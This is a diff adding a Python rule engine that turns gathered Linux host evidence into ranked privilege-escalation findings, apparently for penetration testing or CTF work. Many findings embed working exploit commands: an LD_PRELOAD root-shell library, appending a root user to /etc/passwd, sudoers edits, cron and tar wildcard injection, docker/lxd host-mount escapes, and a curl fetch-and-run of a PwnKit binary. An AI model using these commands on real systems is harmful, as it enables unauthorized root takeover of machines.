@@ -1,0 +1,366 @@
+"""Correlate parsed evidence into ranked, explained privilege-escalation findings.
+
+Every rule is a plain function evidence -> list[Finding]. Nothing here runs a
+command or touches the network; it only reasons over text already collected.
+"""
+from __future__ import annotations
+
+import re
+
+from . import gtfobins
+from .model import Finding
+from .parse import SINGLE_PARSERS
+
+GTFO = "https://gtfobins.github.io/gtfobins/{}/"
+
+SENSITIVE_WRITABLE = re.compile(
+    r"^/(etc/(passwd|shadow|sudoers|sudoers\.d/|crontab|cron\.|ld\.so\.|systemd/)"
+    r"|root/|opt/|srv/|usr/local/|var/www/|usr/s?bin/|s?bin/|usr/lib/)"
+)
+
+
+def build_evidence(sections: dict[str, str]) -> dict:
+    """Run the per-section parsers over a split bundle."""
+    ev: dict = {}
+    for name, body in sections.items():
+        parser = SINGLE_PARSERS.get(name)
+        ev[name] = parser(body) if parser else body
+    return ev
+
+
+def _basename(p: str) -> str:
+    return p.rsplit("/", 1)[-1]
+
+
+def rule_sudo(ev: dict) -> list[Finding]:
+    sudo = ev.get("sudo")
+    if not sudo:
+        return []
+    out: list[Finding] = []
+    d = sudo["defaults"]
+    for entry in sudo["entries"]:
+        runas_root = re.search(r"\broot\b|\bALL\b", entry["runas"]) is not None
+        conf = "firm" if entry["nopasswd"] else "likely"
+        pw = "" if entry["nopasswd"] else " (your password required)"
+        for cmd in entry["commands"]:
+            if cmd == "ALL" and runas_root:
+                out.append(Finding(
+                    id="sudo-all", title="Full sudo access to run anything as root",
+                    severity="critical", confidence=conf,
+                    summary=f"sudo lets you run ALL commands as {entry['runas']}{pw}.",
+                    commands=["sudo /bin/bash", "sudo su -"],
+                    refs=["https://gtfobins.github.io/gtfobins/bash/"]))
+                continue
+            path = cmd.split()[0] if cmd and cmd != "ALL" else cmd
+            exploit = gtfobins.lookup(path, "sudo") if path.startswith("/") else None
+            base = _basename(path)
+            if exploit:
+                note = []
+                if base in gtfobins.WRITE_PRIMITIVE:
+                    note.append("This gives a file read/write as root, not a direct shell.")
+                if gtfobins.normalise(path) in gtfobins.HINTS:
+                    note.append(gtfobins.HINTS[gtfobins.normalise(path)])
+                note.append(f"The sudo rule shown is `{cmd}` — keep its path/args.")
+                out.append(Finding(
+                    id=f"sudo-gtfo-{base}", title=f"sudo {base} -> root shell (GTFOBins)",
+                    severity="critical" if runas_root else "high", confidence=conf,
+                    summary=f"You may run {path} via sudo{pw}; {base} can spawn a root shell.",
+                    commands=[exploit], notes=note,
+                    refs=[GTFO.format(gtfobins.normalise(path))]))
+            elif path.startswith("/"):
+                out.append(Finding(
+                    id=f"sudo-custom-{base}", title=f"sudo {base} — review for escalation",
+                    severity="medium", confidence="possible",
+                    summary=f"You may run {path} via sudo{pw}. Not a known GTFOBins binary; "
+                            "check if it reads files, runs sub-commands, or follows a writable path.",
+                    notes=["Look for: it calling other programs by relative name (PATH hijack), "
+                           "reading/writing root files, or an injectable argument."]))
+    # LD_PRELOAD / LD_LIBRARY_PATH preserved across sudo
+    keep = {k.upper() for k in d["env_keep"]}
+    if "LD_PRELOAD" in keep or "LD_LIBRARY_PATH" in keep:
+        out.append(Finding(
+            id="sudo-ld-preload", title="sudo preserves LD_PRELOAD -> root shell",
+            severity="high", confidence="firm",
+            summary="env_keep lets LD_PRELOAD survive into a sudo'd program; load your own library as root.",
+            commands=[
+                "cat > /tmp/x.c <<'EOF'\n#include <stdlib.h>\n#include <unistd.h>\n"
+                "void _init(){setuid(0);system(\"/bin/sh\");}\nEOF",
+                "gcc -fPIC -shared -nostartfiles -o /tmp/x.so /tmp/x.c",
+                "sudo LD_PRELOAD=/tmp/x.so <any-allowed-command>",
+            ],
+            refs=["https://www.hackingarticles.in/linux-privilege-escalation-using-ld_preload/"]))
+    if d["setenv"]:
+        out.append(Finding(
+            id="sudo-setenv", title="sudo SETENV lets you inject environment variables",
+            severity="medium", confidence="possible",
+            summary="A SETENV tag means you can pass LD_PRELOAD/BASH_ENV etc. into the sudo'd command."))
+    return out
+
+
+def rule_suid(ev: dict) -> list[Finding]:
+    out: list[Finding] = []
+    for path in ev.get("suid", []) or []:
+        base = _basename(path)
+        exploit = gtfobins.lookup(path, "suid")
+        if exploit:
+            note = []
+            if base in gtfobins.WRITE_PRIMITIVE:
+                note.append("Read/write as root, not a direct shell.")
+            if gtfobins.normalise(path) in gtfobins.HINTS:
+                note.append(gtfobins.HINTS[gtfobins.normalise(path)])
+            out.append(Finding(
+                id=f"suid-{base}", title=f"SUID {base} -> root shell (GTFOBins)",
+                severity="high", confidence="firm",
+                summary=f"{path} has the SUID bit and runs as root; {base} can keep those privileges.",
+                commands=[exploit], notes=note,
+                refs=[GTFO.format(gtfobins.normalise(path))]))
+        elif base == "pkexec":
+            out.append(Finding(
+                id="suid-pkexec", title="SUID pkexec — likely PwnKit (CVE-2021-4034)",
+                severity="high", confidence="likely",
+                summary="pkexec is SUID; unpatched versions give instant root via PwnKit.",
+                commands=["# build & run: https://github.com/ly4k/PwnKit",
+                          "curl -L -o PwnKit https://github.com/ly4k/PwnKit/releases/latest/download/PwnKit; chmod +x PwnKit; ./PwnKit"],
+                notes=["Check the version is vulnerable (polkit < 0.120 on most distros before Jan 2022)."],
+                refs=["https://www.qualys.com/2022/01/25/cve-2021-4034/pwnkit.txt"]))
+        elif _is_default_suid(path):
+            continue  # normal system SUID (su, mount, passwd...) — not noise-worthy
+        else:
+            out.append(Finding(
+                id=f"suid-custom-{base}", title=f"Unusual SUID binary: {base}",
+                severity="medium", confidence="possible",
+                summary=f"{path} is SUID-root and not a standard system binary. "
+                        "Reverse it or run strings/ltrace: custom SUIDs often call other programs unsafely.",
+                notes=["Check for calls to system()/popen(), relative command names (PATH hijack), "
+                       "or an injectable argument."]))
+    return out
+
+
+DEFAULT_SUID = {
+    "su", "sudo", "mount", "umount", "passwd", "chsh", "chfn", "gpasswd", "newgrp",
+    "pkexec", "ping", "ping6", "fusermount", "fusermount3", "ntfs-3g", "pppd",
+    "dbus-daemon-launch-helper", "polkit-agent-helper-1", "ssh-keysign", "unix_chkpwd",
+    "at", "chrome-sandbox", "vmware-user-suid-wrapper", "snap-confine", "mount.nfs",
+}
+
+
+def _is_default_suid(path: str) -> bool:
+    return _basename(path) in DEFAULT_SUID
+
+
+def rule_caps(ev: dict) -> list[Finding]:
+    out: list[Finding] = []
+    for path, caps in ev.get("caps", []) or []:
+        base = _basename(path)
+        if "cap_setuid" in caps:
+            exploit = gtfobins.lookup(path, "capabilities") or gtfobins.lookup(path, "suid")
+            out.append(Finding(
+                id=f"cap-setuid-{base}", title=f"cap_setuid on {base} -> root shell",
+                severity="high", confidence="firm",
+                summary=f"{path} carries cap_setuid, so it can set uid 0 and drop you into a root shell.",
+                commands=[exploit] if exploit else [
+                    f"{path} -c 'import os; os.setuid(0); os.system(\"/bin/sh\")'  # if it is an interpreter"],
+                refs=[GTFO.format(gtfobins.normalise(path))]))
+        elif "cap_dac_read_search" in caps or "cap_dac_override" in caps:
+            out.append(Finding(
+                id=f"cap-dac-{base}", title=f"{caps} on {base} — read/write any file",
+                severity="high", confidence="likely",
+                summary=f"{path} can bypass file permission checks; read /etc/shadow or write a root file.",
+                notes=["cap_dac_read_search reads any file; cap_dac_override also writes."]))
+        elif "cap_setuid" not in caps:
+            out.append(Finding(
+                id=f"cap-other-{base}", title=f"Capability {caps} on {base}",
+                severity="medium", confidence="possible",
+                summary=f"{path} has {caps}; check GTFOBins for a capability escalation.",
+                refs=[GTFO.format(gtfobins.normalise(path))]))
+    return out
+
+
+def rule_writable(ev: dict) -> list[Finding]:
+    out: list[Finding] = []
+    writable = ev.get("writable", []) or []
+    for path in writable:
+        p = path.split()[0] if path else path
+        if p == "/etc/passwd":
+            out.append(Finding(
+                id="writable-passwd", title="/etc/passwd is writable -> instant root",
+                severity="critical", confidence="firm",
+                summary="You can edit /etc/passwd, so add a root user with a password you know.",
+                commands=["openssl passwd -1 -salt x pass123   # -> copy the hash below",
+                          "echo 'r00t:$1$x$HASH:0:0:root:/root:/bin/bash' >> /etc/passwd",
+                          "su r00t   # password: pass123"]))
+        elif p == "/etc/shadow":
+            out.append(Finding(
+                id="writable-shadow", title="/etc/shadow is writable -> reset root password",
+                severity="critical", confidence="firm",
+                summary="Replace root's hash with one you control, then su.",
+                commands=["openssl passwd -6 pass123   # put this hash in root's shadow field",
+                          "su root   # password: pass123"]))
+        elif p.startswith("/etc/sudoers"):
+            out.append(Finding(
+                id="writable-sudoers", title=f"{p} is writable -> grant yourself sudo",
+                severity="critical", confidence="firm",
+                summary="Add a NOPASSWD rule for your user.",
+                commands=[f"echo '$(whoami) ALL=(ALL) NOPASSWD: ALL' >> {p}", "sudo /bin/bash"]))
+    # cross-reference: a cron-run script that is writable
+    cron_paths = _cron_script_paths(ev)
+    writable_set = {w.split()[0] for w in writable}
+    for sp in cron_paths:
+        if sp in writable_set or _dir_writable(sp, writable_set):
+            out.append(Finding(
+                id=f"cron-writable-{_basename(sp)}", title=f"root cron runs writable script {sp}",
+                severity="high", confidence="firm",
+                summary=f"A root cron job executes {sp}, which you can modify; it runs as root on the next tick.",
+                commands=[f"echo 'cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash' >> {sp}",
+                          "# wait for the cron tick, then:", "/tmp/rootbash -p"]))
+    return out
+
+
+def _cron_script_paths(ev: dict) -> list[str]:
+    out = []
+    for line in ev.get("crontab", []) or []:
+        for tok in line.split():
+            if tok.startswith("/") and ("." in _basename(tok) or "/bin/" not in tok):
+                out.append(tok)
+    return out
+
+
+def _dir_writable(path: str, writable_set: set[str]) -> bool:
+    d = path.rsplit("/", 1)[0]
+    return d in writable_set
+
+
+def rule_cron(ev: dict) -> list[Finding]:
+    out: list[Finding] = []
+    for line in ev.get("crontab", []) or []:
+        # wildcard injection (tar/rsync/zip/chown with *)
+        if re.search(r"\b(tar|rsync|zip|chown|chmod|7z)\b.*\*", line):
+            tool = re.search(r"\b(tar|rsync|zip|chown|chmod|7z)\b", line).group(1)
+            out.append(Finding(
+                id=f"cron-wildcard-{tool}", title=f"root cron uses {tool} with a wildcard -> injection",
+                severity="high", confidence="likely",
+                summary=f"`{line.strip()}` expands `*` in a directory you may control; "
+                        f"drop files named like {tool} options to run commands as root.",
+                commands=_wildcard_commands(tool),
+                refs=["https://www.hackingarticles.in/exploiting-wildcard-for-privilege-escalation/"]))
+        # PATH set in crontab to something writable, or relative command names
+        m = re.match(r"PATH\s*=\s*(\S+)", line)
+        if m and any(d in ("/tmp", ".", "") for d in m.group(1).split(":")):
+            out.append(Finding(
+                id="cron-path", title="cron PATH includes a writable/relative entry",
+                severity="medium", confidence="possible",
+                summary=f"cron PATH is {m.group(1)}; if a job calls a bare command name you can plant it."))
+    return out
+
+
+def _wildcard_commands(tool: str) -> list[str]:
+    if tool == "tar":
+        return ["echo 'cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash' > shell.sh",
+                "touch -- '--checkpoint=1'",
+                "touch -- '--checkpoint-action=exec=sh shell.sh'",
+                "# next cron tick runs it as root, then: /tmp/rootbash -p"]
+    if tool in ("chown", "chmod"):
+        return ["touch -- '--reference=/some/root/file'  # abuse --reference to change ownership/mode"]
+    return ["# plant files whose names look like options for " + tool]
+
+
+def rule_groups(ev: dict) -> list[Finding]:
+    ident = ev.get("id") or ev.get("groups") or {}
+    groups = ident.get("groups", []) if isinstance(ident, dict) else []
+    out: list[Finding] = []
+    if "docker" in groups:
+        out.append(Finding(
+            id="group-docker", title="You are in the docker group -> root",
+            severity="critical", confidence="firm",
+            summary="The docker group is root-equivalent; mount the host filesystem into a container.",
+            commands=["docker run -v /:/mnt --rm -it alpine chroot /mnt sh"],
+            refs=["https://gtfobins.github.io/gtfobins/docker/"]))
+    if "lxd" in groups or "lxc" in groups:
+        out.append(Finding(
+            id="group-lxd", title="You are in the lxd group -> root",
+            severity="critical", confidence="firm",
+            summary="Launch a privileged container with the host disk mounted.",
+            commands=["# import a small image, then:",
+                      "lxc init alpine r -c security.privileged=true",
+                      "lxc config device add r host disk source=/ path=/mnt/root recursive=true",
+                      "lxc start r && lxc exec r /bin/sh   # then chroot /mnt/root"],
+            refs=["https://www.hackingarticles.in/lxd-privilege-escalation/"]))
+    if "disk" in groups:
+        out.append(Finding(
+            id="group-disk", title="You are in the disk group -> read any file",
+            severity="high", confidence="likely",
+            summary="disk group can read/write raw block devices; use debugfs to read /etc/shadow or write files.",
+            commands=["debugfs /dev/sda1   # then: cat /etc/shadow"]))
+    if "adm" in groups:
+        out.append(Finding(
+            id="group-adm", title="You are in the adm group -> read logs",
+            severity="low", confidence="possible",
+            summary="adm can read system logs; hunt for leaked credentials in /var/log."))
+    return out
+
+
+def rule_nfs(ev: dict) -> list[Finding]:
+    out: list[Finding] = []
+    for line in ev.get("nfs", []) or []:
+        if "no_root_squash" in line:
+            share = line.split()[0]
+            out.append(Finding(
+                id="nfs-no-root-squash", title=f"NFS export {share} has no_root_squash -> root",
+                severity="high", confidence="likely",
+                summary=f"{share} trusts your remote root; mount it, drop a SUID root shell, run it on the box.",
+                commands=[f"# on your machine (as root):",
+                          f"mount -o rw,vers=3 TARGET:{share} /mnt",
+                          "cp /bin/bash /mnt/rootbash; chmod 4755 /mnt/rootbash",
+                          "# on the target: /path/rootbash -p"],
+                refs=["https://www.hackingarticles.in/linux-privilege-escalation-using-misconfigured-nfs/"]))
+    return out
+
+
+# kernel release -> (title, cve, upper-exclusive-bound tuple or None, note)
+def rule_kernel(ev: dict) -> list[Finding]:
+    rel = ev.get("kernel")
+    if not rel:
+        return []
+    ver = _ver_tuple(rel)
+    out: list[Finding] = []
+
+    def before(a):  # ver < a
+        return ver < a
+
+    if ver and (2, 6, 22) <= ver < (4, 8, 3):
+        out.append(Finding(
+            id="kernel-dirtycow", title="Kernel may be vulnerable to Dirty COW (CVE-2016-5195)",
+            severity="high", confidence="possible",
+            summary=f"Kernel {rel} is in the Dirty COW range; a race in COW memory gives root.",
+            notes=["Kernel exploits can crash the target — use last, and prefer the dirtycow 'passwd' variant."],
+            refs=["https://github.com/dirtycow/dirtycow.github.io/wiki/PoCs"]))
+    if ver and (5, 8, 0) <= ver < (5, 16, 11):
+        out.append(Finding(
+            id="kernel-dirtypipe", title="Kernel may be vulnerable to Dirty Pipe (CVE-2022-0847)",
+            severity="high", confidence="possible",
+            summary=f"Kernel {rel} is in the Dirty Pipe range; overwrite read-only files (e.g. /etc/passwd) as any user.",
+            notes=["Patched in 5.16.11 / 5.15.25 / 5.10.102 — verify the exact point release."],
+            refs=["https://dirtypipe.cm4all.com/"]))
+    if ver and before((3, 0, 0)):
+        out.append(Finding(
+            id="kernel-old", title=f"Very old kernel {rel} — many public exploits",
+            severity="medium", confidence="possible",
+            summary="Search exploit-db for this exact release; pre-3.0 kernels have many local roots."))
+    return out
+
+
+def _ver_tuple(rel: str) -> tuple[int, int, int] | None:
+    m = re.match(r"(\d+)\.(\d+)\.(\d+)", rel)
+    return tuple(int(x) for x in m.groups()) if m else None  # type: ignore
+
+
+RULES = [rule_sudo, rule_suid, rule_caps, rule_writable, rule_cron,
+         rule_groups, rule_nfs, rule_kernel]
+
+
+def analyze(ev: dict) -> list[Finding]:
+    findings: list[Finding] = []
+    for rule in RULES:
+        findings += rule(ev)
+    findings.sort(key=lambda f: f.rank)
+    return findings
